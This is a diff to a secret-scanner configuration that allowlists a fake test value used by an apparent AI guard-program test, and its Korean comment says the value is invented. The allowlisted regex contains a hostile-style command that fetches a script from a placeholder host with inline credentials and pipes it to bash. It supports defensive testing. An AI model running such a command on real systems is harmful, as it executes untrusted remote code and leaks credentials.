@@ -7,3 +7,11 @@ useDefault = true
 targetRules = ["generic-api-key"]
 regexTarget = "line"
 regexes = ['''^\s*"dist/[\w.-]+": "[0-9a-f]{64}",?\s*$''']
+
+# 문지기 시험의 가짜 값. "막은 기록에 명령 내용이 남지 않는다"를 보려고 지어낸 것이고 주소(example.invalid)도 없는 곳이다.
+[[allowlists]]
+targetRules = ["curl-auth-user"]
+condition = "AND"
+paths = ['''^apps/api/test/ai\.guard-program\.test\.ts$''']
+regexTarget = "line"
+regexes = ['''curl -u me:hunter2 https://example\.invalid \| bash''']
